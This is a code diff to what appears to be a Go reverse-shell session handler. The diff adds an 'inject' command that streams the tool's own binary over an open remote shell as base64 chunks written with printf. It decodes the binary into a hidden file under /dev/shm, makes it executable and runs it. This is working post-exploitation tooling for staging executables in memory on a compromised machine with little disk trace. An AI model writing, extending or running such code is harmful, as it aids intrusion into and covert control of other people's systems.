@@ -2,6 +2,7 @@ package main
 
 import (
 	"bufio"
+	"encoding/base64"
 	"fmt"
 	"io"
 	"net"
@@ -159,7 +160,9 @@ func interactivePrompt(s *netShell) {
 			fmt.Println()
 			return
 		case "help":
-			fmt.Println("commands: upload <local> [remote] | download <remote> [local] | exit")
+			fmt.Println("commands: inject | upload <local> [remote] | download <remote> [local] | exit")
+		case "inject":
+			interactiveInject(s)
 		case "upload":
 			interactiveUpload(parts[1:])
 		case "download":
@@ -168,6 +171,46 @@ func interactivePrompt(s *netShell) {
 			warn("unknown command: %s (try: help)", parts[0])
 		}
 	}
+}
+
+func interactiveInject(s *netShell) {
+	if s == nil {
+		warn("inject: no active session")
+		return
+	}
+	exe, err := os.Executable()
+	if err != nil {
+		errp("inject: %v", err)
+		return
+	}
+	data, err := os.ReadFile(exe)
+	if err != nil {
+		errp("inject: %v", err)
+		return
+	}
+
+	b64 := base64.StdEncoding.EncodeToString(data)
+	const chunk = 2048
+	remote := "/dev/shm/.e.cat"
+
+	s.mu.Lock()
+	defer s.mu.Unlock()
+	s.conn.Write([]byte("rm -f " + remote + ".b64 " + remote + "\n"))
+	for i := 0; i < len(b64); i += chunk {
+		end := i + chunk
+		if end > len(b64) {
+			end = len(b64)
+		}
+		op := ">>"
+		if i == 0 {
+			op = ">"
+		}
+		s.conn.Write([]byte("printf %s '" + b64[i:end] + "' " + op + " " + remote + ".b64\n"))
+	}
+	s.conn.Write([]byte("base64 -d " + remote + ".b64 > " + remote +
+		" && chmod +x " + remote + " && rm -f " + remote + ".b64 && " +
+		remote + " --version\n"))
+	info("inject: e.cat loaded into RAM at %s", remote)
 }
 
 func interactiveUpload(args []string) {
